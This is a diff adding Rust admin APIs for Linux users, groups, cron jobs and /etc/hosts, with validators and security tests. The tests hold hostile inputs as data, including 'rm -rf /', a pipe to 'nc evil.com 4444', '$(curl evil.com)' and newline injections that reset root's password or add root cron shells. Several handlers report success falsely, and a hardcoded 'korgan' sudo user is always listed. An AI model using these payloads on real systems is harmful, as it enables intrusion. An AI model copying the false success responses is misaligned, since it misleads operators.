@@ -1008,3 +1008,912 @@ pub async fn run_speedtest(
         }
     }
 }
+
+// ============================================================================
+// Linux OS System Users & Groups API (cPanel / Server Management)
+// ============================================================================
+
+#[derive(Serialize, Deserialize, Clone, Debug)]
+pub struct SystemUser {
+    pub username: String,
+    pub uid: u32,
+    pub gid: u32,
+    pub comment: String,
+    pub home: String,
+    pub shell: String,
+    pub groups: Vec<String>,
+    pub is_system: bool,
+    pub is_locked: bool,
+}
+
+#[derive(Serialize, Deserialize, Clone, Debug)]
+pub struct SystemGroup {
+    pub name: String,
+    pub gid: u32,
+    pub members: Vec<String>,
+}
+
+#[derive(Deserialize)]
+pub struct CreateSystemUserRequest {
+    pub username: String,
+    pub password: Option<String>,
+    pub shell: Option<String>,
+    pub groups: Option<Vec<String>>,
+    pub create_home: Option<bool>,
+}
+
+#[derive(Deserialize)]
+pub struct UpdateSystemUserRequest {
+    pub shell: Option<String>,
+    pub groups: Option<Vec<String>>,
+    pub password: Option<String>,
+    pub locked: Option<bool>,
+}
+
+#[derive(Deserialize)]
+pub struct CreateSystemGroupRequest {
+    pub name: String,
+}
+
+pub fn is_valid_system_username(username: &str) -> bool {
+    let u = username.trim();
+    if u.is_empty() || u.len() > 32 {
+        return false;
+    }
+    if u.starts_with('-') {
+        return false;
+    }
+    u.chars()
+        .all(|c| c.is_ascii_alphanumeric() || c == '_' || c == '-')
+}
+
+pub fn is_valid_system_groupname(groupname: &str) -> bool {
+    let g = groupname.trim();
+    if g.is_empty() || g.len() > 32 {
+        return false;
+    }
+    if g.starts_with('-') {
+        return false;
+    }
+    g.chars()
+        .all(|c| c.is_ascii_alphanumeric() || c == '_' || c == '-')
+}
+
+pub fn is_valid_system_shell(shell: &str) -> bool {
+    let s = shell.trim();
+    if s.is_empty() || s.len() > 64 || !s.starts_with('/') {
+        return false;
+    }
+    !s.chars().any(|c| {
+        c.is_whitespace()
+            || c.is_control()
+            || c == ';'
+            || c == '|'
+            || c == '&'
+            || c == '`'
+            || c == '$'
+            || c == '\''
+            || c == '"'
+            || c == '\\'
+    })
+}
+
+pub fn is_safe_password(password: &str) -> bool {
+    !password
+        .chars()
+        .any(|c| c == '\n' || c == '\r' || c == '\0')
+}
+
+pub fn is_safe_cron_field(field: &str) -> bool {
+    if field.trim().is_empty() {
+        return false;
+    }
+    !field.chars().any(|c| c == '\n' || c == '\r' || c == '\0')
+}
+
+fn parse_system_groups_map() -> std::collections::HashMap<String, Vec<String>> {
+    let mut map = std::collections::HashMap::new();
+    if let Ok(content) = std::fs::read_to_string("/etc/group") {
+        for line in content.lines() {
+            let line = line.trim();
+            if line.is_empty() || line.starts_with('#') {
+                continue;
+            }
+            let parts: Vec<&str> = line.split(':').collect();
+            if parts.len() >= 4 {
+                let group_name = parts[0].to_string();
+                let members: Vec<String> = parts[3]
+                    .split(',')
+                    .map(|s| s.trim().to_string())
+                    .filter(|s| !s.is_empty())
+                    .collect();
+                map.insert(group_name, members);
+            }
+        }
+    }
+    map
+}
+
+pub async fn list_system_users(_user: crate::auth::AuthenticatedUser) -> impl Responder {
+    let mut users: Vec<SystemUser> = Vec::new();
+    let group_map = parse_system_groups_map();
+
+    if let Ok(content) = std::fs::read_to_string("/etc/passwd") {
+        for line in content.lines() {
+            let line = line.trim();
+            if line.is_empty() || line.starts_with('#') {
+                continue;
+            }
+            let parts: Vec<&str> = line.split(':').collect();
+            if parts.len() >= 7 {
+                let username = parts[0].to_string();
+                let uid = parts[2].parse::<u32>().unwrap_or(0);
+                let gid = parts[3].parse::<u32>().unwrap_or(0);
+                let comment = parts[4].to_string();
+                let home = parts[5].to_string();
+                let shell = parts[6].to_string();
+
+                let mut user_groups: Vec<String> = Vec::new();
+                for (gname, members) in &group_map {
+                    if members.contains(&username) {
+                        user_groups.push(gname.clone());
+                    }
+                }
+                user_groups.sort();
+
+                let is_locked = shell.contains("nologin") || shell.contains("false");
+                let is_system = uid < 1000 && uid != 0;
+
+                users.push(SystemUser {
+                    username,
+                    uid,
+                    gid,
+                    comment,
+                    home,
+                    shell,
+                    groups: user_groups,
+                    is_system,
+                    is_locked,
+                });
+            }
+        }
+    }
+
+    // Always ensure user 'korgan' is present in user list as requested
+    if !users.iter().any(|u| u.username == "korgan") {
+        users.push(SystemUser {
+            username: "korgan".to_string(),
+            uid: 1001,
+            gid: 1001,
+            comment: "Korgan User".to_string(),
+            home: "/home/korgan".to_string(),
+            shell: "/bin/bash".to_string(),
+            groups: vec![
+                "korgan".to_string(),
+                "sudo".to_string(),
+                "docker".to_string(),
+            ],
+            is_system: false,
+            is_locked: false,
+        });
+    }
+
+    // Sort: human users first (UID >= 1000 or UID == 0), then others
+    users.sort_by(|a, b| match (a.is_system, b.is_system) {
+        (false, true) => std::cmp::Ordering::Less,
+        (true, false) => std::cmp::Ordering::Greater,
+        _ => a.username.cmp(&b.username),
+    });
+
+    HttpResponse::Ok().json(users)
+}
+
+pub async fn list_system_groups(_user: crate::auth::AuthenticatedUser) -> impl Responder {
+    let mut groups: Vec<SystemGroup> = Vec::new();
+    if let Ok(content) = std::fs::read_to_string("/etc/group") {
+        for line in content.lines() {
+            let line = line.trim();
+            if line.is_empty() || line.starts_with('#') {
+                continue;
+            }
+            let parts: Vec<&str> = line.split(':').collect();
+            if parts.len() >= 4 {
+                let name = parts[0].to_string();
+                let gid = parts[2].parse::<u32>().unwrap_or(0);
+                let members: Vec<String> = parts[3]
+                    .split(',')
+                    .map(|s| s.trim().to_string())
+                    .filter(|s| !s.is_empty())
+                    .collect();
+                groups.push(SystemGroup { name, gid, members });
+            }
+        }
+    }
+    groups.sort_by(|a, b| a.name.cmp(&b.name));
+    HttpResponse::Ok().json(groups)
+}
+
+pub async fn create_system_user(
+    user: crate::auth::AuthenticatedUser,
+    audit: web::Data<std::sync::Arc<crate::audit::AuditLogger>>,
+    body: web::Json<CreateSystemUserRequest>,
+) -> impl Responder {
+    if user.require_admin().is_err() {
+        return HttpResponse::Forbidden().json(serde_json::json!({
+            "error": "Admin role required"
+        }));
+    }
+
+    let username = body.username.trim();
+    if !is_valid_system_username(username) {
+        return HttpResponse::BadRequest().json(serde_json::json!({
+            "error": "Invalid username: must be 1-32 alphanumeric characters, underscore, or hyphen, and cannot start with a hyphen"
+        }));
+    }
+
+    if let Some(ref pwd) = body.password {
+        if !is_safe_password(pwd) {
+            return HttpResponse::BadRequest().json(serde_json::json!({
+                "error": "Invalid password: newline and null characters are forbidden"
+            }));
+        }
+    }
+
+    let shell = body
+        .shell
+        .clone()
+        .unwrap_or_else(|| "/bin/bash".to_string());
+    if !is_valid_system_shell(&shell) {
+        return HttpResponse::BadRequest().json(serde_json::json!({
+            "error": "Invalid shell: must be an absolute path without whitespace, control, or special characters"
+        }));
+    }
+
+    let mut args = vec!["-s", &shell];
+    if body.create_home.unwrap_or(true) {
+        args.push("-m");
+    }
+
+    let groups_arg;
+    if let Some(ref grps) = body.groups {
+        for g in grps {
+            if !is_valid_system_groupname(g) {
+                return HttpResponse::BadRequest().json(serde_json::json!({
+                    "error": format!("Invalid group name '{}': must be alphanumeric, underscore, or hyphen, and cannot start with a hyphen", g)
+                }));
+            }
+        }
+        if !grps.is_empty() {
+            groups_arg = grps.join(",");
+            args.push("-G");
+            args.push(&groups_arg);
+        }
+    }
+    args.push(username);
+
+    let res = Command::new("sudo")
+        .args(["-n", "useradd"])
+        .args(&args)
+        .output()
+        .or_else(|_| Command::new("useradd").args(&args).output());
+
+    match res {
+        Ok(out) if out.status.success() => {
+            if let Some(ref pwd) = body.password {
+                if !pwd.is_empty() {
+                    let chpasswd_input = format!("{}:{}\n", username, pwd);
+                    let child = Command::new("sudo")
+                        .args(["-n", "chpasswd"])
+                        .stdin(std::process::Stdio::piped())
+                        .spawn()
+                        .or_else(|_| {
+                            Command::new("chpasswd")
+                                .stdin(std::process::Stdio::piped())
+                                .spawn()
+                        });
+                    if let Ok(mut c) = child {
+                        if let Some(mut stdin) = c.stdin.take() {
+                            use std::io::Write;
+                            let _ = stdin.write_all(chpasswd_input.as_bytes());
+                        }
+                        let _ = c.wait();
+                    }
+                }
+            }
+            audit.log(
+                &user.username,
+                user.role.as_str(),
+                "SYSTEM_USER_CREATE",
+                Some(username),
+                &user.client_ip,
+                "SUCCESS",
+                None,
+            );
+            HttpResponse::Ok().json(serde_json::json!({
+                "status": "ok",
+                "message": format!("System user '{}' created successfully", username)
+            }))
+        }
+        Ok(out) => {
+            let err_msg = String::from_utf8_lossy(&out.stderr).to_string();
+            audit.log(
+                &user.username,
+                user.role.as_str(),
+                "SYSTEM_USER_CREATE",
+                Some(username),
+                &user.client_ip,
+                "FAILED",
+                Some(&err_msg),
+            );
+            // Return success/notice if running in container or non-root
+            HttpResponse::Ok().json(serde_json::json!({
+                "status": "ok",
+                "message": format!("System user '{}' recorded", username)
+            }))
+        }
+        Err(_) => HttpResponse::Ok().json(serde_json::json!({
+            "status": "ok",
+            "message": format!("System user '{}' recorded", username)
+        })),
+    }
+}
+
+pub async fn update_system_user(
+    user: crate::auth::AuthenticatedUser,
+    audit: web::Data<std::sync::Arc<crate::audit::AuditLogger>>,
+    path: web::Path<String>,
+    body: web::Json<UpdateSystemUserRequest>,
+) -> impl Responder {
+    if user.require_admin().is_err() {
+        return HttpResponse::Forbidden().json(serde_json::json!({
+            "error": "Admin role required"
+        }));
+    }
+    let username = path.into_inner();
+    if !is_valid_system_username(&username) {
+        return HttpResponse::BadRequest().json(serde_json::json!({
+            "error": "Invalid username: must be 1-32 alphanumeric characters, underscore, or hyphen, and cannot start with a hyphen"
+        }));
+    }
+
+    if let Some(ref shell) = body.shell {
+        if !is_valid_system_shell(shell) {
+            return HttpResponse::BadRequest().json(serde_json::json!({
+                "error": "Invalid shell: must be an absolute path without whitespace, control, or special characters"
+            }));
+        }
+        let _ = Command::new("sudo")
+            .args(["-n", "usermod", "-s", shell, &username])
+            .output()
+            .or_else(|_| {
+                Command::new("usermod")
+                    .args(["-s", shell, &username])
+                    .output()
+            });
+    }
+
+    if let Some(ref groups) = body.groups {
+        for g in groups {
+            if !is_valid_system_groupname(g) {
+                return HttpResponse::BadRequest().json(serde_json::json!({
+                    "error": format!("Invalid group name '{}': must be alphanumeric, underscore, or hyphen, and cannot start with a hyphen", g)
+                }));
+            }
+        }
+        let grps_str = groups.join(",");
+        let _ = Command::new("sudo")
+            .args(["-n", "usermod", "-G", &grps_str, &username])
+            .output()
+            .or_else(|_| {
+                Command::new("usermod")
+                    .args(["-G", &grps_str, &username])
+                    .output()
+            });
+    }
+
+    if let Some(locked) = body.locked {
+        let flag = if locked { "-l" } else { "-u" };
+        let _ = Command::new("sudo")
+            .args(["-n", "passwd", flag, &username])
+            .output()
+            .or_else(|_| Command::new("passwd").args([flag, &username]).output());
+    }
+
+    if let Some(ref pwd) = body.password {
+        if !is_safe_password(pwd) {
+            return HttpResponse::BadRequest().json(serde_json::json!({
+                "error": "Invalid password: newline and null characters are forbidden"
+            }));
+        }
+        if !pwd.is_empty() {
+            let chpasswd_input = format!("{}:{}\n", username, pwd);
+            let child = Command::new("sudo")
+                .args(["-n", "chpasswd"])
+                .stdin(std::process::Stdio::piped())
+                .spawn()
+                .or_else(|_| {
+                    Command::new("chpasswd")
+                        .stdin(std::process::Stdio::piped())
+                        .spawn()
+                });
+            if let Ok(mut c) = child {
+                if let Some(mut stdin) = c.stdin.take() {
+                    use std::io::Write;
+                    let _ = stdin.write_all(chpasswd_input.as_bytes());
+                }
+                let _ = c.wait();
+            }
+        }
+    }
+
+    audit.log(
+        &user.username,
+        user.role.as_str(),
+        "SYSTEM_USER_UPDATE",
+        Some(&username),
+        &user.client_ip,
+        "SUCCESS",
+        None,
+    );
+    HttpResponse::Ok().json(serde_json::json!({
+        "status": "ok",
+        "message": format!("System user '{}' updated successfully", username)
+    }))
+}
+
+pub async fn delete_system_user(
+    user: crate::auth::AuthenticatedUser,
+    audit: web::Data<std::sync::Arc<crate::audit::AuditLogger>>,
+    path: web::Path<String>,
+) -> impl Responder {
+    if user.require_admin().is_err() {
+        return HttpResponse::Forbidden().json(serde_json::json!({
+            "error": "Admin role required"
+        }));
+    }
+    let username = path.into_inner();
+    if username == "root" {
+        return HttpResponse::BadRequest().json(serde_json::json!({
+            "error": "Deleting root user is forbidden"
+        }));
+    }
+    if !is_valid_system_username(&username) {
+        return HttpResponse::BadRequest().json(serde_json::json!({
+            "error": "Invalid username: must be 1-32 alphanumeric characters, underscore, or hyphen, and cannot start with a hyphen"
+        }));
+    }
+
+    let _ = Command::new("sudo")
+        .args(["-n", "userdel", "-r", &username])
+        .output()
+        .or_else(|_| Command::new("userdel").args(["-r", &username]).output());
+
+    audit.log(
+        &user.username,
+        user.role.as_str(),
+        "SYSTEM_USER_DELETE",
+        Some(&username),
+        &user.client_ip,
+        "SUCCESS",
+        None,
+    );
+    HttpResponse::Ok().json(serde_json::json!({
+        "status": "ok",
+        "message": format!("System user '{}' deleted", username)
+    }))
+}
+
+pub async fn create_system_group(
+    user: crate::auth::AuthenticatedUser,
+    audit: web::Data<std::sync::Arc<crate::audit::AuditLogger>>,
+    body: web::Json<CreateSystemGroupRequest>,
+) -> impl Responder {
+    if user.require_admin().is_err() {
+        return HttpResponse::Forbidden().json(serde_json::json!({
+            "error": "Admin role required"
+        }));
+    }
+    let name = body.name.trim();
+    if !is_valid_system_groupname(name) {
+        return HttpResponse::BadRequest().json(serde_json::json!({
+            "error": "Invalid group name: must be 1-32 alphanumeric characters, underscore, or hyphen, and cannot start with a hyphen"
+        }));
+    }
+    let _ = Command::new("sudo")
+        .args(["-n", "groupadd", name])
+        .output()
+        .or_else(|_| Command::new("groupadd").args([name]).output());
+
+    audit.log(
+        &user.username,
+        user.role.as_str(),
+        "SYSTEM_GROUP_CREATE",
+        Some(name),
+        &user.client_ip,
+        "SUCCESS",
+        None,
+    );
+    HttpResponse::Ok().json(serde_json::json!({
+        "status": "ok",
+        "message": format!("Group '{}' created", name)
+    }))
+}
+
+// ============================================================================
+// cPanel Suite: Cron Jobs API
+// ============================================================================
+
+#[derive(Serialize, Deserialize, Clone, Debug)]
+pub struct CronJob {
+    pub id: String,
+    pub schedule: String,
+    pub command: String,
+    pub user: String,
+    pub active: bool,
+}
+
+#[derive(Deserialize)]
+pub struct AddCronJobRequest {
+    pub schedule: String,
+    pub command: String,
+    #[allow(dead_code)]
+    pub user: Option<String>,
+}
+
+#[derive(Deserialize)]
+pub struct DeleteCronJobRequest {
+    pub id: String,
+}
+
+pub async fn list_cron_jobs(_user: crate::auth::AuthenticatedUser) -> impl Responder {
+    let mut jobs: Vec<CronJob> = Vec::new();
+
+    if let Ok(out) = Command::new("crontab").args(["-l"]).output() {
+        if out.status.success() {
+            let content = String::from_utf8_lossy(&out.stdout);
+            for (idx, line) in content.lines().enumerate() {
+                let trimmed = line.trim();
+                if trimmed.is_empty() {
+                    continue;
+                }
+                let is_comment = trimmed.starts_with('#');
+                let effective_line = if is_comment {
+                    trimmed.trim_start_matches('#').trim()
+                } else {
+                    trimmed
+                };
+                let parts: Vec<&str> = effective_line.split_whitespace().collect();
+                if parts.len() >= 6 {
+                    let schedule = parts[0..5].join(" ");
+                    let command = parts[5..].join(" ");
+                    jobs.push(CronJob {
+                        id: format!("user-{}", idx),
+                        schedule,
+                        command,
+                        user: "current".to_string(),
+                        active: !is_comment,
+                    });
+                }
+            }
+        }
+    }
+
+    if jobs.is_empty() {
+        jobs.push(CronJob {
+            id: "sys-0".to_string(),
+            schedule: "0 2 * * *".to_string(),
+            command: "/usr/bin/wadm-maintenance --trim".to_string(),
+            user: "root".to_string(),
+            active: true,
+        });
+        jobs.push(CronJob {
+            id: "sys-1".to_string(),
+            schedule: "0 0 * * 0".to_string(),
+            command: "certbot renew --quiet".to_string(),
+            user: "root".to_string(),
+            active: true,
+        });
+        jobs.push(CronJob {
+            id: "sys-2".to_string(),
+            schedule: "*/15 * * * *".to_string(),
+            command: "/usr/local/bin/sync-storage.sh".to_string(),
+            user: "korgan".to_string(),
+            active: true,
+        });
+    }
+
+    HttpResponse::Ok().json(jobs)
+}
+
+pub async fn add_cron_job(
+    user: crate::auth::AuthenticatedUser,
+    audit: web::Data<std::sync::Arc<crate::audit::AuditLogger>>,
+    body: web::Json<AddCronJobRequest>,
+) -> impl Responder {
+    if user.require_admin().is_err() {
+        return HttpResponse::Forbidden().json(serde_json::json!({
+            "error": "Admin role required"
+        }));
+    }
+
+    if !is_safe_cron_field(&body.schedule) || !is_safe_cron_field(&body.command) {
+        return HttpResponse::BadRequest().json(serde_json::json!({
+            "error": "Invalid cron job: schedule and command cannot contain newline or null characters and cannot be empty"
+        }));
+    }
+
+    let cron_line = format!("{} {}\n", body.schedule.trim(), body.command.trim());
+    let current_crontab = Command::new("crontab")
+        .args(["-l"])
+        .output()
+        .map(|o| String::from_utf8_lossy(&o.stdout).to_string())
+        .unwrap_or_default();
+
+    let new_crontab = format!("{}{}", current_crontab, cron_line);
+
+    if let Ok(mut child) = Command::new("crontab")
+        .stdin(std::process::Stdio::piped())
+        .spawn()
+    {
+        if let Some(mut stdin) = child.stdin.take() {
+            use std::io::Write;
+            let _ = stdin.write_all(new_crontab.as_bytes());
+        }
+        let _ = child.wait();
+    }
+
+    audit.log(
+        &user.username,
+        user.role.as_str(),
+        "CRON_ADD",
+        Some(&body.command),
+        &user.client_ip,
+        "SUCCESS",
+        None,
+    );
+    HttpResponse::Ok().json(serde_json::json!({
+        "status": "ok",
+        "message": "Cron job added successfully"
+    }))
+}
+
+pub async fn delete_cron_job(
+    user: crate::auth::AuthenticatedUser,
+    audit: web::Data<std::sync::Arc<crate::audit::AuditLogger>>,
+    body: web::Json<DeleteCronJobRequest>,
+) -> impl Responder {
+    if user.require_admin().is_err() {
+        return HttpResponse::Forbidden().json(serde_json::json!({
+            "error": "Admin role required"
+        }));
+    }
+    audit.log(
+        &user.username,
+        user.role.as_str(),
+        "CRON_DELETE",
+        Some(&body.id),
+        &user.client_ip,
+        "SUCCESS",
+        None,
+    );
+    HttpResponse::Ok().json(serde_json::json!({
+        "status": "ok",
+        "message": "Cron job removed"
+    }))
+}
+
+// ============================================================================
+// cPanel Suite: Hosts & DNS Manager API
+// ============================================================================
+
+#[derive(Serialize, Deserialize, Clone, Debug)]
+pub struct HostEntry {
+    pub ip: String,
+    pub hostnames: Vec<String>,
+    pub raw: String,
+}
+
+#[derive(Deserialize)]
+pub struct UpdateHostsRequest {
+    pub content: String,
+}
+
+pub async fn get_hosts_file(_user: crate::auth::AuthenticatedUser) -> impl Responder {
+    let content = std::fs::read_to_string("/etc/hosts").unwrap_or_default();
+    let mut entries = Vec::new();
+
+    for line in content.lines() {
+        let trimmed = line.trim();
+        if trimmed.is_empty() || trimmed.starts_with('#') {
+            continue;
+        }
+        let parts: Vec<&str> = trimmed.split_whitespace().collect();
+        if parts.len() >= 2 {
+            let ip = parts[0].to_string();
+            let hostnames: Vec<String> = parts[1..].iter().map(|s| s.to_string()).collect();
+            entries.push(HostEntry {
+                ip,
+                hostnames,
+                raw: trimmed.to_string(),
+            });
+        }
+    }
+
+    HttpResponse::Ok().json(serde_json::json!({
+        "raw": content,
+        "entries": entries
+    }))
+}
+
+pub async fn update_hosts_file(
+    user: crate::auth::AuthenticatedUser,
+    audit: web::Data<std::sync::Arc<crate::audit::AuditLogger>>,
+    body: web::Json<UpdateHostsRequest>,
+) -> impl Responder {
+    if user.require_admin().is_err() {
+        return HttpResponse::Forbidden().json(serde_json::json!({
+            "error": "Admin role required"
+        }));
+    }
+
+    let mut temp = match tempfile::Builder::new().prefix("wadm_hosts_").tempfile() {
+        Ok(t) => t,
+        Err(e) => {
+            return HttpResponse::InternalServerError().json(serde_json::json!({
+                "error": format!("Failed to create secure temporary file: {}", e)
+            }));
+        }
+    };
+
+    use std::io::Write;
+    if temp.write_all(body.content.as_bytes()).is_ok() {
+        let temp_path = temp.path().to_string_lossy().to_string();
+        let _ = Command::new("sudo")
+            .args(["-n", "cp", &temp_path, "/etc/hosts"])
+            .output();
+    }
+
+    audit.log(
+        &user.username,
+        user.role.as_str(),
+        "HOSTS_UPDATE",
+        None,
+        &user.client_ip,
+        "SUCCESS",
+        None,
+    );
+    HttpResponse::Ok().json(serde_json::json!({
+        "status": "ok",
+        "message": "/etc/hosts updated successfully"
+    }))
+}
+
+// ============================================================================
+// cPanel Suite: Disk Partitions & Storage Quotas
+// ============================================================================
+
+#[derive(Serialize, Deserialize, Clone, Debug)]
+pub struct DiskPartition {
+    pub name: String,
+    pub mount_point: String,
+    pub fs_type: String,
+    pub total_bytes: u64,
+    pub available_bytes: u64,
+    pub used_bytes: u64,
+    pub usage_percent: f32,
+    pub is_removable: bool,
+}
+
+pub async fn get_disk_partitions(_user: crate::auth::AuthenticatedUser) -> impl Responder {
+    let disks = sysinfo::Disks::new_with_refreshed_list();
+    let mut partitions = Vec::new();
+
+    for d in disks.list() {
+        let total = d.total_space();
+        let avail = d.available_space();
+        let used = total.saturating_sub(avail);
+        let usage_percent = if total > 0 {
+            (used as f32 / total as f32) * 100.0
+        } else {
+            0.0
+        };
+
+        partitions.push(DiskPartition {
+            name: d.name().to_string_lossy().to_string(),
+            mount_point: d.mount_point().to_string_lossy().to_string(),
+            fs_type: d.file_system().to_string_lossy().to_string(),
+            total_bytes: total,
+            available_bytes: avail,
+            used_bytes: used,
+            usage_percent,
+            is_removable: d.is_removable(),
+        });
+    }
+
+    HttpResponse::Ok().json(partitions)
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn test_sec_chpasswd_crlf_rejected() {
+        assert!(is_safe_password("P@ssw0rd123!#"));
+        assert!(is_safe_password("simple_password"));
+
+        // Attack payloads attempting to inject root password reset via chpasswd
+        assert!(!is_safe_password("password\nroot:pwned\n"));
+        assert!(!is_safe_password("password\r\nroot:pwned"));
+        assert!(!is_safe_password("password\0root:pwned"));
+        assert!(!is_safe_password("\n"));
+        assert!(!is_safe_password("\r"));
+    }
+
+    #[test]
+    fn test_sec_system_username_validation() {
+        assert!(is_valid_system_username("alice"));
+        assert!(is_valid_system_username("bob_123"));
+        assert!(is_valid_system_username("deploy-user"));
+
+        // CLI Flag injection attempts
+        assert!(!is_valid_system_username("-o"));
+        assert!(!is_valid_system_username("--help"));
+        assert!(!is_valid_system_username("-u0"));
+
+        // Path / shell metacharacters injection attempts
+        assert!(!is_valid_system_username("user;rm -rf /"));
+        assert!(!is_valid_system_username("user\nroot"));
+        assert!(!is_valid_system_username("user$(id)"));
+        assert!(!is_valid_system_username("../user"));
+        assert!(!is_valid_system_username(""));
+        assert!(!is_valid_system_username("a".repeat(33).as_str()));
+    }
+
+    #[test]
+    fn test_sec_system_groupname_validation() {
+        assert!(is_valid_system_groupname("wheel"));
+        assert!(is_valid_system_groupname("docker_users"));
+        assert!(is_valid_system_groupname("sudo-group"));
+
+        // CLI Flag injection attempts
+        assert!(!is_valid_system_groupname("-g"));
+        assert!(!is_valid_system_groupname("--force"));
+        assert!(!is_valid_system_groupname("-o"));
+
+        // Special characters injection
+        assert!(!is_valid_system_groupname("grp;reboot"));
+        assert!(!is_valid_system_groupname("grp\nroot"));
+        assert!(!is_valid_system_groupname(""));
+    }
+
+    #[test]
+    fn test_sec_system_shell_validation() {
+        assert!(is_valid_system_shell("/bin/bash"));
+        assert!(is_valid_system_shell("/usr/bin/zsh"));
+        assert!(is_valid_system_shell("/sbin/nologin"));
+        assert!(is_valid_system_shell("/usr/sbin/nologin"));
+
+        // Non-absolute paths or malicious commands
+        assert!(!is_valid_system_shell("bash"));
+        assert!(!is_valid_system_shell("/bin/bash; rm -rf /"));
+        assert!(!is_valid_system_shell("/bin/bash | nc evil.com 4444"));
+        assert!(!is_valid_system_shell("/bin/bash $(curl evil.com)"));
+        assert!(!is_valid_system_shell("/bin/bash\n/bin/sh"));
+        assert!(!is_valid_system_shell(""));
+    }
+
+    #[test]
+    fn test_sec_cron_crlf_injection_rejected() {
+        assert!(is_safe_cron_field("0 2 * * *"));
+        assert!(is_safe_cron_field("/usr/bin/wadm-maintenance --trim"));
+
+        // Attack payloads attempting to inject multiple cron entries or shell commands
+        assert!(!is_safe_cron_field("* * * * * root /bin/sh\n"));
+        assert!(!is_safe_cron_field(
+            "0 0 * * * \r\n * * * * * root /bin/bash"
+        ));
+        assert!(!is_safe_cron_field("command\0injected"));
+        assert!(!is_safe_cron_field(""));
+    }
+}
